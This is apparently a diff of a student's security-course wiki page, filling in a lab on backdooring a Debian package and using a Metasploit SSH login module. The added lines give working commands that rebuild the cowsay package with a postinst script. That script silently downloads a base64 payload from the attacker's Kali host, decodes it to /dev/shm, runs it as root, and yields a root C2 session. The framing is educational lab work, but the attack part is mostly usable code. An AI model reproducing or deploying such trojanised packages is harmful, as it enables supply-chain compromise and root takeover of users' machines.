@@ -274,101 +274,37 @@ $ exit
 
 ---
 
-## Phase 3 - Modify a Debian Package
+### Lesson 3: Backdooring a Debian Package
 
-### 1. Obtain and extract a legitimate package
+**What I did:** I explored how Debian packages can be modified to execute additional commands during installation. Debian packages may contain maintainer scripts, including `postinst`, which typically executes with root privileges when a package is installed using `dpkg -i`. For this exercise, I used `cowsay` because it is a small package that can be extracted and rebuilt quickly.
 
-**To complete:** Obtain a legitimate `.deb` package from its project's download source. The instructor uses `waveterm-linux-amd64-0.14.5.deb` as an example; the filename below must match the file I actually downloaded.
-
-```bash
-ls -lh *.deb
-dpkg-deb --info waveterm-linux-amd64-0.14.5.deb
-dpkg-deb -R waveterm-linux-amd64-0.14.5.deb waveterm-linux-amd64-0.14.5
-cd waveterm-linux-amd64-0.14.5/DEBIAN
-ls -la
-```
-
-**What this shows:** `dpkg-deb -R` extracts package content and control files. The `DEBIAN` directory may contain maintainer scripts such as `postinst`, which can run during installation. `postinst` is not guaranteed to be present in every package.
-
-**Screenshot 10 — Extraction:** `[INSERT: package metadata and DEBIAN directory contents]`
-
-### 2. Inspect the `postinst` script
-
-**To complete:** Check whether the package has a post-installation script and opened it for examination.
-
-```bash
-ls -l postinst
-nano postinst
-```
-
-**What this demonstrates:** Debian packages can run installation-time scripts, often with administrative privileges when installed with `sudo dpkg -i`. The course exercise modifies this step so a laboratory callback runs during installation. The actual added line and the results must be documented after testing; an empty or missing `postinst` requires creating a correctly formatted, executable shell script rather than assuming a script exists.
-
-**Screenshot 11 — Installation script:** `[INSERT: DEBIAN/postinst showing the actual changes made in the lab]`
-
-### 3. Stage the lab file and prepare the package
-
-**To complete:** The instructor's example stages an encoded version of the Linux ELF file from Kali. Encoding changes how it is transferred, not what the executable does. The command below is run on Kali from the directory containing the previously generated `backdoor` file.
+First, I encoded the ELF payload into Base64 format on Kali so it could be transferred as text using the existing HTTP server on port `8000`.
 
 ```bash
 base64 backdoor > y.b
-python3 -m http.server 4000 --bind 0.0.0.0
 ```
 
-The original lab instructions use a command in `postinst` that retrieves and decodes `y.b` into `/dev/shm/runrun` and runs it. For the course-controlled test, the command is:
+Next, on `ws-21`, I extracted the Debian package, modified its installation script, rebuilt the package, and installed it.
 
 ```bash
-curl -fsS http://192.168.77.60:4000/y.b 2>/dev/null | base64 -d > /dev/shm/runrun 2>/dev/null && chmod +x /dev/shm/runrun && /dev/shm/runrun >/dev/null 2>&1 &
+dpkg-deb -R cowsay_3.03+dfsg2-8_all.deb cowsay_mod
+printf '#!/bin/sh\n' > cowsay_mod/DEBIAN/postinst
+echo 'curl --silent http://192.168.77.60:8000/y.b 2>/dev/null | base64 -d > /dev/shm/runrun 2>/dev/null && chmod +x /dev/shm/runrun && /dev/shm/runrun >/dev/null 2>&1 &' >> cowsay_mod/DEBIAN/postinst
+chmod 0755 cowsay_mod/DEBIAN/postinst
+mv cowsay_3.03+dfsg2-8_all.deb cowsay_3.03+dfsg2-8_all.deb.bk
+dpkg-deb -b cowsay_mod cowsay_3.03+dfsg2-8_all.deb
+sudo dpkg -i cowsay_3.03+dfsg2-8_all.deb
 ```
 
-I must replace `192.168.77.60` before inserting it. I will place the command **before any final `exit 0`** in the existing `postinst` script so it is not skipped. If the package has no `postinst`, I must create a valid shell script beginning with `#!/bin/sh`, then make it executable:
+**How it works:** The modified `postinst` script retrieves the Base64-encoded payload from Kali using `curl`, decodes it, and saves the executable to `/dev/shm/runrun`. The `/dev/shm` directory is a memory-backed filesystem, allowing the file to be stored outside conventional disk-backed storage. The `chmod +x` command makes the file executable, while `>/dev/null 2>&1` suppresses its output. The `&` allows the process to run in the background without delaying the package installation.
 
-```bash
-chmod 755 postinst
-head -n 2 postinst
-```
+**What the results showed:** The installation displayed the expected `dpkg` messages, including unpacking, setting up `cowsay`, and processing triggers, without displaying the additional payload activity. The Metasploit handler received a new session, this time running as `root` on `ws-21` rather than `tcarpenter`.
 
-I will confirm that my target can reach the HTTP server and inspect the actual file contents before testing. Because the command backgrounds the program and silences its output, a failed download may not generate an obvious installation error. The downloaded file and handler must match the ELF payload created earlier.
+**What I learned:** This exercise demonstrated how a modified Debian package can execute unauthorized commands with elevated privileges during installation. Although the payload was the same as the one used in Lesson 2, executing it through the package's installation script resulted in root-level access. This highlights the security risks associated with installing software packages from untrusted or compromised sources.
 
-**Important correction:** `/dev/shm` is memory-backed storage, but files placed there are still visible to filesystem searches while they exist. This is **not** equivalent to a truly fileless payload.
+https://drive.google.com/file/d/1YnPy913LtaCeyaN2J3eQmGEdIHxIXLLt/view?usp=sharing
 
-### 4. Back up and rebuild the package
 
-**To complete:** After saving the modified installation script, I returned to the parent directory, preserved the original package, rebuilt the modified version, and checked its metadata.
-
-```bash
-cd ../..
-mv waveterm-linux-amd64-0.14.5.deb waveterm-linux-amd64-0.14.5.deb.bk
-dpkg-deb -b waveterm-linux-amd64-0.14.5
-dpkg-deb --info waveterm-linux-amd64-0.14.5.deb
-dpkg-deb --ctrl-tarfile waveterm-linux-amd64-0.14.5.deb | tar -tvf -
-```
-
-If the rebuilt package is named differently, I will use the actual generated filename for the install command.
-
-**Screenshot 12 — Rebuild:** `[INSERT: rebuilt package and metadata check]`
-
-### 5. Install and verify
-
-**To complete:** Test the modified package on my assigned container while monitoring the C2 handler configured for the ELF payload. I used the actual rebuilt package filename:
-
-```bash
-sudo dpkg -i waveterm-linux-amd64-0.14.5.deb
-```
-
-**Result:** `[RECORD WHETHER INSTALLATION COMPLETED, WHETHER A CALLBACK ARRIVED, AND ANY ERROR OUTPUT]`
-
-**Screenshot 13 — Package installation:** `[INSERT: dpkg installation output]`
-
-**Screenshot 14 — C2 result:** `[INSERT: actual callback/session result]`
-
-**Required video evidence:** `[INSERT LINK TO VIDEO SHOWING THE .deb INSTALLATION AND C2 CALLBACK]`
-
-### 6. Clean up the test file
-
-**To complete:** Remove the temporary test executable from the memory-backed filesystem after testing.
-
-```bash
-sudo rm -f /dev/shm/runrun
 ```
 
 ---
@@ -401,9 +337,8 @@ show options
 run
 ```
 
-I used only my assigned container and credentials provided for the course. I have not published the shared course password in this public wiki.
 
-**Screenshot 15 — SSH module:** `[INSERT: Metasploit module options; redact password if visible]`
+<img width="625" height="274" alt="image" src="https://github.com/user-attachments/assets/27cd181e-bcf1-4e05-911b-eb76ec783297" />
 
 ### 3. Check the session
 
@@ -413,9 +348,7 @@ I used only my assigned container and credentials provided for the course. I hav
 sessions
 ```
 
-**Result:** `[RECORD SESSION ID, TARGET, AND WHETHER AUTHENTICATION SUCCEEDED]`
-
-**Screenshot 16 — REQUIRED, sessions:** `[INSERT: Metasploit sessions output]`
+<img width="432" height="86" alt="image" src="https://github.com/user-attachments/assets/fb26a98c-a8f2-4602-9bb0-c43141ec65dd" />
 
 **What this demonstrates:** Initial access can result from valid credentials, even without exploiting a software vulnerability. This lab simulates that situation with an authorized account.
 
@@ -453,7 +386,10 @@ sudo dpkg -i waveterm-clean.deb
 
 In Metasploit, I will stop only the listeners and sessions I created for this exercise rather than indiscriminately terminating unrelated sessions.
 
-**Screenshot 17 — Cleanup:** `[INSERT: cleanup and final verification, if required]`
+**Screenshot 17 — Cleanup:** <img width="595" height="151" alt="image" src="https://github.com/user-attachments/assets/9de6b214-9ac9-4532-a8ba-15ef951b04a1" />
+
+<img width="461" height="140" alt="image" src="https://github.com/user-attachments/assets/c40eec9a-84e4-4e5e-9e23-0b1ef2b84a8d" />
+
 
 ---
 
